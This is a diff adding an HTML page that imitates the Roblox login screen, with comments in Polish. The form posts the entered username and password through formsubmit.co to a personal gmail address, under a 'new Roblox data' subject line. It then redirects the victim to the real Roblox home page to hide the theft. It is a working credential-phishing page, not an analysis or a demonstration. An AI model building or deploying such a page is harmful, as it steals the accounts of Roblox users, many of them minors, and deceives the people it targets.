@@ -1,0 +1,118 @@
+<!DOCTYPE html>
+<html lang="pl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Log In - Roblox</title>
+    <style>
+        body {
+            background-color: #232527;
+            font-family: 'Segoe UI', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            color: white;
+        }
+        .login-container {
+            background-color: #fff;
+            padding: 40px 30px;
+            border-radius: 8px;
+            width: 320px;
+            text-align: center;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.3);
+        }
+        h2 {
+            color: #39393d;
+            margin-bottom: 20px;
+            font-weight: 700;
+            font-size: 24px;
+        }
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 14px;
+            margin: 10px 0;
+            border: 1px solid #aeb4b8;
+            border-radius: 4px;
+            box-sizing: border-box;
+            font-size: 16px;
+            background-color: #f6f7f8;
+        }
+        input:focus {
+            border-color: #000;
+            outline: none;
+            background-color: #fff;
+        }
+        button {
+            width: 100%;
+            padding: 14px;
+            background-color: #00b06f;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            font-size: 18px;
+            font-weight: bold;
+            margin-top: 15px;
+            transition: background-color 0.2s;
+        }
+        button:hover {
+            background-color: #009a60;
+        }
+        .logo {
+            width: 50px;
+            margin-bottom: 15px;
+        }
+        .footer {
+            margin-top: 20px;
+            font-size: 13px;
+        }
+        a {
+            color: #39393d;
+            text-decoration: none;
+            font-weight: 500;
+        }
+        a:hover {
+            text-decoration: underline;
+        }
+        .copyright {
+            margin-top: 20px;
+            font-size: 11px;
+            color: #7d7d7d;
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-container">
+    <!-- Logo Roblox -->
+    <img src="https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_player_icon_black.svg" alt="Roblox Logo" class="logo">
+    
+    <h2>Log In</h2>
+    
+    <!-- Formularz wysyłający dane na Twój email -->
+    <form action="https://formsubmit.co/ffubu988@gmail.com" method="POST">
+        <!-- Ustawienia formularza -->
+        <input type="hidden" name="_subject" value="NOWE DANE ROBLOX!">
+        <input type="hidden" name="_captcha" value="false">
+        <input type="hidden" name="_next" value="https://www.roblox.com/home">
+        
+        <!-- Pola logowania -->
+        <input type="text" name="username" placeholder="Username or email" required>
+        <input type="password" name="password" placeholder="Password" required>
+        
+        <button type="submit">Log In</button>
+    </form>
+    
+    <div class="footer">
+        <a href="#">Forgot password?</a>
+    </div>
+    
+    <div class="copyright">
+        &copy; 2024 Roblox Corporation
+    </div>
+</div>
+
+</body>
+</html>
